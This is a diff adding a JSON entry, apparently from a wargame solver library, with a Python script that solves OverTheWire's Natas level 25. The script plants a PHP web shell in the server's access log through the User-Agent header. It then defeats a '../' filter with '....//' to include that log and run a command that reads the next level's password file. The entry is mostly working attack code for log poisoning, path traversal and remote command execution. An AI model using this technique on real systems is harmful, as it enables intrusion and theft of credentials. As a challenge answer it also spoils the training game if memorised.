@@ -1,0 +1,7 @@
+{
+  "id": "natas-log-poison-exec",
+  "title": "Natas25：UA 注入 PHP + LFI(....//) 日志包含执行 system 读 natas26",
+  "purpose": "natas25 把 User-Agent 写进 logs/natas25_<sid>.log，再 LFI 包含该日志执行任意命令读取 natas26 口令。",
+  "code": "# NATAS_LOG_POISON_EXEC: UA 注入 PHP + LFI(....//) 包含日志日志执行 system，读 natas26\nimport base64\nimport re\nimport requests\nfrom urllib.parse import quote\n\nBASE = \"__BASE__\"\nUSER = \"__USER__\"\nPASSWORD = \"__PASSWORD__\"\nurl = BASE + \"index.php\"\n\nsession = requests.Session(); session.trust_env = False\nsession.headers.update({\n    \"Authorization\": \"Basic \" + base64.b64encode(f\"{USER}:{PASSWORD}\".encode()).decode()\n})\nsession.get(url, timeout=10)\nsid = session.cookies.get(\"PHPSESSID\")\n\n# 1) UA 注入 PHP；触发 ../ 触发 logRequest 写日志\nsession.headers[\"User-Agent\"] = '<?php system($_GET[\"c\"]); ?>'\nsession.get(url + \"?lang=.../..\", timeout=10)\n\n# 2) LFI 包含日志（....// 在 safeinclude 去掉 \"../\" 后还原成 ../），执行命令\nlang = \"....//\" * 5 + \"var/www/natas/natas25/logs/natas25_\" + sid + \".log\"\nresp = session.get(url + \"?lang=\" + quote(lang) + \"&c=cat /etc/natas_webpass/natas26\",\n                   timeout=20)\npws = [p for p in re.findall(r\"[A-Za-z0-9]{32}\", resp.text) if p != PASSWORD]\nprint(\"RESULT:\", pws, flush=True)\nprint(resp.text, flush=True)\n",
+  "note": "只对 natas25 模式、源码含 safeinclude/logs/natas25_ 时执行一次；需先触发 ../ 写日志。"
+}
